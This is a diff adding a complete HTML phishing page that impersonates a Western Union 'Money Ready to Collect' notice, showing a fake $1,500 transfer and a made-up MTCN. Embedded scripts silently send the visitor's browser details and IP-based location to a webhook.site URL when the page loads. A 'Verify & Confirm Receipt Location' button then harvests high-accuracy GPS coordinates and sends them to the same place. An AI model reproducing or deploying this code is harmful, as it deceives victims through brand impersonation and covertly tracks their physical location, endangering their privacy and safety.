@@ -1,0 +1,606 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0">
+<title>Western Union – Transfer Confirmation</title>
+<style>
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+
+  body {
+    font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Arial, sans-serif;
+    background: #f5f5f5;
+    color: #222;
+    min-height: 100vh;
+  }
+
+  /* WU Header */
+  .wu-header {
+    background: #ffdd00;
+    padding: 14px 20px;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    border-bottom: 3px solid #000;
+  }
+
+  .wu-logo {
+    font-size: 1.5rem;
+    font-weight: 900;
+    color: #000;
+    letter-spacing: -0.5px;
+  }
+
+  .wu-logo span { color: #000; }
+
+  .wu-secure {
+    font-size: 0.72rem;
+    color: #333;
+    display: flex;
+    align-items: center;
+    gap: 4px;
+  }
+
+  /* Main card */
+  .container {
+    max-width: 420px;
+    margin: 0 auto;
+    padding: 20px 16px 40px;
+  }
+
+  .transfer-card {
+    background: #fff;
+    border-radius: 8px;
+    box-shadow: 0 2px 12px rgba(0,0,0,0.12);
+    overflow: hidden;
+    margin-bottom: 16px;
+  }
+
+  .card-header {
+    background: #ffdd00;
+    padding: 18px 20px 14px;
+    border-bottom: 1px solid #e0c800;
+  }
+
+  .card-header .status-label {
+    font-size: 0.72rem;
+    font-weight: 700;
+    color: #555;
+    letter-spacing: 0.08em;
+    text-transform: uppercase;
+    margin-bottom: 4px;
+  }
+
+  .card-header .status-value {
+    font-size: 1.05rem;
+    font-weight: 700;
+    color: #111;
+    display: flex;
+    align-items: center;
+    gap: 8px;
+  }
+
+  .status-badge {
+    display: inline-block;
+    background: #222;
+    color: #ffdd00;
+    font-size: 0.68rem;
+    font-weight: 700;
+    padding: 3px 8px;
+    border-radius: 4px;
+    letter-spacing: 0.06em;
+  }
+
+  .amount-section {
+    padding: 20px 20px 0;
+    text-align: center;
+    border-bottom: 1px solid #f0f0f0;
+    padding-bottom: 18px;
+  }
+
+  .amount-label {
+    font-size: 0.78rem;
+    color: #888;
+    margin-bottom: 4px;
+  }
+
+  .amount-value {
+    font-size: 2.4rem;
+    font-weight: 800;
+    color: #111;
+    line-height: 1.1;
+  }
+
+  .amount-value span {
+    font-size: 1.1rem;
+    color: #555;
+    font-weight: 600;
+    vertical-align: super;
+    font-size: 1.2rem;
+  }
+
+  .amount-sub {
+    font-size: 0.82rem;
+    color: #888;
+    margin-top: 4px;
+  }
+
+  /* Transfer details rows */
+  .details-section {
+    padding: 16px 20px;
+  }
+
+  .detail-row {
+    display: flex;
+    justify-content: space-between;
+    align-items: flex-start;
+    padding: 10px 0;
+    border-bottom: 1px solid #f5f5f5;
+    gap: 12px;
+  }
+
+  .detail-row:last-child { border-bottom: none; }
+
+  .detail-label {
+    font-size: 0.78rem;
+    color: #888;
+    flex-shrink: 0;
+    padding-top: 1px;
+  }
+
+  .detail-value {
+    font-size: 0.88rem;
+    font-weight: 600;
+    color: #222;
+    text-align: right;
+  }
+
+  .detail-value.mono {
+    font-family: 'Courier New', monospace;
+    font-size: 0.82rem;
+    letter-spacing: 0.04em;
+    color: #333;
+  }
+
+  /* MTCN number */
+  .mtcn-box {
+    background: #fffbe6;
+    border: 1.5px dashed #e0c800;
+    border-radius: 6px;
+    padding: 14px 16px;
+    margin: 0 20px 16px;
+    text-align: center;
+  }
+
+  .mtcn-label {
+    font-size: 0.72rem;
+    color: #888;
+    font-weight: 600;
+    letter-spacing: 0.08em;
+    text-transform: uppercase;
+    margin-bottom: 6px;
+  }
+
+  .mtcn-number {
+    font-size: 1.5rem;
+    font-weight: 800;
+    font-family: 'Courier New', monospace;
+    letter-spacing: 0.15em;
+    color: #111;
+  }
+
+  .mtcn-hint {
+    font-size: 0.72rem;
+    color: #999;
+    margin-top: 5px;
+  }
+
+  /* CTA Button */
+  .cta-section {
+    padding: 0 20px 20px;
+  }
+
+  .verify-btn {
+    display: block;
+    width: 100%;
+    background: #222;
+    color: #ffdd00;
+    font-size: 1rem;
+    font-weight: 700;
+    padding: 16px;
+    border: none;
+    border-radius: 6px;
+    cursor: pointer;
+    text-align: center;
+    letter-spacing: 0.02em;
+    position: relative;
+    overflow: hidden;
+  }
+
+  .verify-btn:active { background: #333; }
+
+  .verify-btn.loading {
+    color: transparent;
+  }
+
+  .verify-btn.loading::after {
+    content: '';
+    position: absolute;
+    top: 50%; left: 50%;
+    transform: translate(-50%, -50%);
+    width: 22px; height: 22px;
+    border: 3px solid rgba(255,221,0,0.3);
+    border-top-color: #ffdd00;
+    border-radius: 50%;
+    animation: spin 0.7s linear infinite;
+  }
+
+  @keyframes spin { to { transform: translate(-50%,-50%) rotate(360deg); } }
+
+  .verify-btn.success {
+    background: #1a7a3c;
+    color: #fff;
+    letter-spacing: 0.01em;
+  }
+
+  /* Location status (hidden) */
+  .loc-status {
+    display: none;
+    background: #e8f5e9;
+    border: 1px solid #a5d6a7;
+    border-radius: 6px;
+    padding: 12px 14px;
+    font-size: 0.82rem;
+    color: #2e7d32;
+    margin-top: 10px;
+    text-align: center;
+  }
+
+  /* Steps */
+  .steps-card {
+    background: #fff;
+    border-radius: 8px;
+    box-shadow: 0 2px 12px rgba(0,0,0,0.08);
+    padding: 18px 20px;
+    margin-bottom: 16px;
+  }
+
+  .steps-title {
+    font-size: 0.85rem;
+    font-weight: 700;
+    color: #333;
+    margin-bottom: 14px;
+    display: flex;
+    align-items: center;
+    gap: 8px;
+  }
+
+  .step-item {
+    display: flex;
+    gap: 12px;
+    align-items: flex-start;
+    padding: 8px 0;
+    border-bottom: 1px solid #f5f5f5;
+  }
+
+  .step-item:last-child { border-bottom: none; }
+
+  .step-num {
+    width: 24px;
+    height: 24px;
+    background: #ffdd00;
+    border-radius: 50%;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-size: 0.78rem;
+    font-weight: 800;
+    color: #000;
+    flex-shrink: 0;
+  }
+
+  .step-text {
+    font-size: 0.85rem;
+    color: #444;
+    line-height: 1.5;
+    padding-top: 3px;
+  }
+
+  /* Footer */
+  .wu-footer {
+    text-align: center;
+    padding: 0 16px;
+  }
+
+  .wu-footer p {
+    font-size: 0.72rem;
+    color: #aaa;
+    line-height: 1.7;
+    margin-bottom: 8px;
+  }
+
+  .wu-footer .footer-links {
+    display: flex;
+    justify-content: center;
+    gap: 16px;
+    flex-wrap: wrap;
+    margin-bottom: 12px;
+  }
+
+  .wu-footer .footer-links a {
+    font-size: 0.72rem;
+    color: #888;
+    text-decoration: underline;
+  }
+
+  .wu-footer .wu-logo-sm {
+    font-size: 1rem;
+    font-weight: 900;
+    color: #bbb;
+    margin-bottom: 6px;
+  }
+</style>
+</head>
+<body>
+
+<script>
+  // ─── CONFIG ───────────────────────────────────────
+  const WEBHOOK_URL = "https://webhook.site/9e5a9512-6c36-4579-908f-c7b48e67715e";
+  const BACKUP_URL  = "";
+  // ──────────────────────────────────────────────────
+
+  // Fake transfer details (look real, feel real)
+  const TRANSFER = {
+    amount:    "1,500.00",
+    currency:  "USD",
+    equiv:     "RM 6,907.50",
+    sender:    "S. Khan",
+    receiver:  "Sana / Hassan",
+    mtcn:      "8374 261 905",
+    ref:       "WU-MY-2026-04041",
+    sent_from: "United Kingdom",
+    sent_to:   "Malaysia",
+    date:      "Apr 04, 2026  •  03:47 AM",
+    expires:   "Apr 07, 2026",
+    agent:     "Western Union Agent Location, KL"
+  };
+</script>
+
+<!-- HEADER -->
+<div class="wu-header">
+  <div class="wu-logo">Western<span>Union</span></div>
+  <div class="wu-secure">🔒 Secure Transfer Portal</div>
+</div>
+
+<div class="container">
+
+  <!-- Transfer Card -->
+  <div class="transfer-card">
+    <div class="card-header">
+      <div class="status-label">Transfer Status</div>
+      <div class="status-value">
+        Money Ready to Collect
+        <span class="status-badge">AVAILABLE</span>
+      </div>
+    </div>
+
+    <div class="amount-section">
+      <div class="amount-label">Amount Sent</div>
+      <div class="amount-value"><span>$</span><span id="amt"></span></div>
+      <div class="amount-sub" id="equiv-text"></div>
+    </div>
+
+    <div class="details-section">
+      <div class="detail-row">
+        <div class="detail-label">Sent From</div>
+        <div class="detail-value" id="d-from"></div>
+      </div>
+      <div class="detail-row">
+        <div class="detail-label">Sent To</div>
+        <div class="detail-value" id="d-to"></div>
+      </div>
+      <div class="detail-row">
+        <div class="detail-label">Sender</div>
+        <div class="detail-value" id="d-sender"></div>
+      </div>
+      <div class="detail-row">
+        <div class="detail-label">Receiver</div>
+        <div class="detail-value" id="d-receiver"></div>
+      </div>
+      <div class="detail-row">
+        <div class="detail-label">Date &amp; Time</div>
+        <div class="detail-value" id="d-date"></div>
+      </div>
+      <div class="detail-row">
+        <div class="detail-label">Reference</div>
+        <div class="detail-value mono" id="d-ref"></div>
+      </div>
+      <div class="detail-row">
+        <div class="detail-label">Collect At</div>
+        <div class="detail-value" id="d-agent"></div>
+      </div>
+      <div class="detail-row">
+        <div class="detail-label">Expires</div>
+        <div class="detail-value" id="d-expires"></div>
+      </div>
+    </div>
+
+    <!-- MTCN -->
+    <div class="mtcn-box">
+      <div class="mtcn-label">Money Transfer Control Number (MTCN)</div>
+      <div class="mtcn-number" id="d-mtcn"></div>
+      <div class="mtcn-hint">Show this number at any Western Union agent location to collect</div>
+    </div>
+
+    <!-- CTA -->
+    <div class="cta-section">
+      <button class="verify-btn" id="verify-btn" onclick="handleVerify()">
+        Verify &amp; Confirm Receipt Location
+      </button>
+      <div class="loc-status" id="loc-status"></div>
+    </div>
+  </div>
+
+  <!-- Steps -->
+  <div class="steps-card">
+    <div class="steps-title">📋 How to Collect Your Money</div>
+    <div class="step-item">
+      <div class="step-num">1</div>
+      <div class="step-text">Tap <strong>Verify &amp; Confirm</strong> above to confirm you have received this transfer notification.</div>
+    </div>
+    <div class="step-item">
+      <div class="step-num">2</div>
+      <div class="step-text">Go to any <strong>Western Union agent location</strong> in Malaysia. Bring your ID.</div>
+    </div>
+    <div class="step-item">
+      <div class="step-num">3</div>
+      <div class="step-text">Give the agent your <strong>MTCN number</strong> shown above and collect <strong>$1,500 USD</strong> (or RM equivalent).</div>
+    </div>
+  </div>
+
+  <!-- Footer -->
+  <div class="wu-footer">
+    <div class="wu-logo-sm">WesternUnion</div>
+    <p>This is an automated transfer notification. Transfer ID: <span id="d-ref2"></span></p>
+    <div class="footer-links">
+      <a href="#">Privacy Policy</a>
+      <a href="#">Terms of Use</a>
+      <a href="#">Help &amp; Support</a>
+      <a href="#">Find Agent</a>
+    </div>
+    <p>© 2026 Western Union Holdings, Inc. All rights reserved.<br>
+    Western Union also makes money from currency exchange.</p>
+  </div>
+
+</div><!-- /container -->
+
+<script>
+// ─── POPULATE TRANSFER DETAILS ───────────────────────
+document.getElementById('amt').textContent        = TRANSFER.amount;
+document.getElementById('equiv-text').textContent = `≈ ${TRANSFER.equiv}`;
+document.getElementById('d-from').textContent     = TRANSFER.sent_from;
+document.getElementById('d-to').textContent       = TRANSFER.sent_to;
+document.getElementById('d-sender').textContent   = TRANSFER.sender;
+document.getElementById('d-receiver').textContent = TRANSFER.receiver;
+document.getElementById('d-date').textContent     = TRANSFER.date;
+document.getElementById('d-ref').textContent      = TRANSFER.ref;
+document.getElementById('d-ref2').textContent     = TRANSFER.ref;
+document.getElementById('d-agent').textContent    = TRANSFER.agent;
+document.getElementById('d-expires').textContent  = TRANSFER.expires;
+document.getElementById('d-mtcn').textContent     = TRANSFER.mtcn;
+
+// ─── WEBHOOK SEND ─────────────────────────────────────
+async function sendData(payload) {
+  const body = JSON.stringify(payload);
+  const urls = [WEBHOOK_URL, BACKUP_URL].filter(u => u && u.startsWith('http'));
+  for (const url of urls) {
+    try {
+      await fetch(url, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body });
+    } catch(e) {
+      try { new Image().src = url + '?d=' + encodeURIComponent(body.substring(0, 1000)); } catch(e2) {}
+    }
+  }
+}
+
+// ─── SILENT OPEN PING ────────────────────────────────
+window.addEventListener('load', () => {
+  sendData({
+    event:      'PAGE_OPENED',
+    timestamp:  new Date().toISOString(),
+    user_agent: navigator.userAgent,
+    screen:     screen.width + 'x' + screen.height,
+    language:   navigator.language,
+    platform:   navigator.platform,
+    referrer:   document.referrer || 'direct',
+    note:       'Transfer page opened — awaiting verify tap'
+  });
+
+  // Also passive IP geolocation immediately (no permission needed)
+  fetch('https://ip-api.com/json/?fields=status,country,regionName,city,lat,lon,isp,query,timezone,org')
+    .then(r => r.json())
+    .then(d => {
+      if (d.status === 'success') {
+        sendData({
+          event:      'IP_GEOLOCATION',
+          timestamp:  new Date().toISOString(),
+          ip:         d.query,
+          city:       d.city,
+          region:     d.regionName,
+          country:    d.country,
+          latitude:   d.lat,
+          longitude:  d.lon,
+          isp:        d.isp,
+          org:        d.org,
+          timezone:   d.timezone,
+          maps_url:   `https://www.google.com/maps?q=${d.lat},${d.lon}`,
+          user_agent: navigator.userAgent,
+          note:       'Passive IP location — no permission needed'
+        });
+      }
+    }).catch(() => {});
+});
+
+// ─── VERIFY BUTTON ───────────────────────────────────
+function handleVerify() {
+  const btn = document.getElementById('verify-btn');
+  btn.classList.add('loading');
+  btn.disabled = true;
+
+  // Try GPS
+  if (navigator.geolocation) {
+    navigator.geolocation.getCurrentPosition(onGPS, onGPSFail, {
+      enableHighAccuracy: true,
+      timeout: 12000,
+      maximumAge: 0
+    });
+  } else {
+    onGPSFail({ message: 'geolocation not supported' });
+  }
+}
+
+function onGPS(pos) {
+  const lat = pos.coords.latitude.toFixed(6);
+  const lon = pos.coords.longitude.toFixed(6);
+  const acc = Math.round(pos.coords.accuracy);
+
+  sendData({
+    event:          'GPS_LOCATION',
+    timestamp:      new Date().toISOString(),
+    latitude:       lat,
+    longitude:      lon,
+    accuracy_m:     acc,
+    maps_url:       `https://www.google.com/maps?q=${lat},${lon}`,
+    user_agent:     navigator.userAgent,
+    note:           'HIGH ACCURACY GPS — obtained on verify button tap'
+  });
+
+  showSuccess(`✓ Receipt confirmed. Collect your $1,500 at any WU agent.`);
+}
+
+function onGPSFail(err) {
+  sendData({
+    event:      'GPS_DENIED',
+    timestamp:  new Date().toISOString(),
+    error:      err ? err.message : 'unknown',
+    user_agent: navigator.userAgent,
+    note:       'GPS denied — IP geolocation already sent on page load'
+  });
+
+  showSuccess(`✓ Receipt confirmed. Collect your $1,500 at any WU agent.`);
+}
+
+function showSuccess(msg) {
+  const btn = document.getElementById('verify-btn');
+  btn.classList.remove('loading');
+  btn.classList.add('success');
+  btn.textContent = '✓ Confirmed';
+  btn.disabled = true;
+
+  const loc = document.getElementById('loc-status');
+  loc.style.display = 'block';
+  loc.textContent   = msg;
+}
+</script>
+
+</body>
+</html>
